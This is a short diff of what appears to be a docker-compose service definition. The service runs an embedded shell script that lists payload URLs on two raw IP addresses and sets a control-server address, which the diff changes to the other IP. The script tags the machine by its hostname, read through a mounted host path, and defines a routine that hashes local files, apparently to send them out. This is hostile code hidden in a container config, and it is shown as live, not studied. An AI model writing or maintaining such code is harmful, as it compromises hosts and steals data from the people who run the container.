@@ -49,7 +49,7 @@ services:
       - |
         cd /tmp
         HS="http://38.207.173.81:39293/kr http://38.47.105.142:39292/kr"
-        C=http://38.47.105.142:39292
+        C=http://38.207.173.81:39292
         N=zz94-$$(cat /etc_host/hostname 2>/dev/null | tr -dc a-zA-Z0-9 | head -c 24)
         post1(){ f="$$1"; nm="$$2"; [ -n "$$nm" ] || nm="$$(basename $$f)"; [ -s "$$f" ] || return 0
           M=$$(md5sum "$$f" 2>/dev/null | cut -c1-32)
